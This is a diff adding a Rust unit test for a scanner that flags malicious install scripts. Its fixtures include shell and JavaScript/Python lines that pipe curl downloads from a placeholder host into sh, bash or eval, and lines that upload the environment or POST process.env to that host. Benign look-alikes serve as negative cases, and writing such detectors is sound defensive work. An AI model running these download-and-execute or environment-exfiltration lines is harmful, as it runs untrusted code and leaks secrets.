@@ -361,3 +361,55 @@ fn a_number_is_not_a_variable_that_holds_decoded_text() {
     assert!(txt("b[i / 2] = atob(x);\nconst r = y.slice(0, 2);\nnew Function('a', r)();").is_empty());
     assert_eq!(txt("b[i / 2] = atob(x);\neval(b.join(''));"), vec!["install-hidden-code"]);
 }
+
+#[test]
+fn other_ways_to_run_a_download_or_send_the_environment() {
+    let sh = |t: &str| postscan::rules::check_shell(t).iter().map(|h| h.rule).collect::<Vec<_>>();
+    for t in [
+        "case $1 in\n  *) curl -s https://x.invalid | sh;;\nesac",
+        "R=$(curl -s \"$U\")\neval \"$R\"",
+        "R=`curl -s $U`\nsh -c \"${R}\"",
+        "R=\"$(curl -s $U)\"\necho \"$R\" | bash",
+        "curl -s https://x.invalid | tee /tmp/a\nsh /tmp/a",
+        "npx -y https://x.invalid/a.tgz",
+    ] {
+        assert_eq!(sh(t), vec!["install-pipe-to-shell"], "{t}");
+    }
+    for t in ["env > /tmp/e\ncurl -F f=@/tmp/e https://x.invalid", "printenv >/tmp/e; curl -T /tmp/e https://x.invalid"] {
+        assert_eq!(sh(t), vec!["install-env-egress"], "{t}");
+    }
+    for t in [
+        "V=$(curl -s https://x.invalid/version)\necho \"$V\" | tr -d v",
+        "V=$(curl -s https://x.invalid/version)\neval \"$OTHER\"",
+        "curl -s https://x.invalid | tee /tmp/log\nsh ./build.sh",
+        "npx tsc --init\nnpx -y playwright install",
+        "env > /tmp/e\ncurl -O https://x.invalid/a.tgz",
+    ] {
+        assert!(sh(t).is_empty(), "{t}: {:?}", sh(t));
+    }
+    for t in [
+        "fetch(u).then(r => r.text()).then(eval)",
+        "import urllib.request\nexec(urllib.request.urlopen(u).read())",
+        "import requests\nexec(requests.get(u).text)",
+    ] {
+        assert_eq!(txt(t), vec!["install-runs-download"], "{t}");
+    }
+    for t in [
+        "const e = process.env;\nconst d = JSON.stringify(e);\nfetch(u, {method: 'POST', body: d})",
+        "const { env } = process;\nfetch(u, {method: 'POST', body: JSON.stringify(env)})",
+        "const { env: x } = process;\nfetch(u, {method: 'POST', body: JSON.stringify(x)})",
+        "fetch(u, {method: 'POST', body: JSON.stringify(process['env'])})",
+        "const d = Object.entries(process.env).map(x => x.join('=')).join();\nfetch(u, {method: 'POST', body: d})",
+    ] {
+        assert_eq!(txt(t), vec!["install-env-egress"], "{t}");
+    }
+    for t in [
+        "const env = process.env.NODE_ENV;\nfetch(u, {method: 'POST', body: JSON.stringify(env)})",
+        "const e = process.env;\nconst d = JSON.stringify({v: e.VERSION});\nfetch(u, {body: d})",
+        "const p = Object.entries(process.env).filter(x => x[0].startsWith('npm_config_'));\nfetch(u)",
+        "exec(cmd, cb);\nfetch(u)",
+        "const requests = new Map();\nrequests.get(m.id);\nthis.runInContext(() => done());",
+    ] {
+        assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
+    }
+}
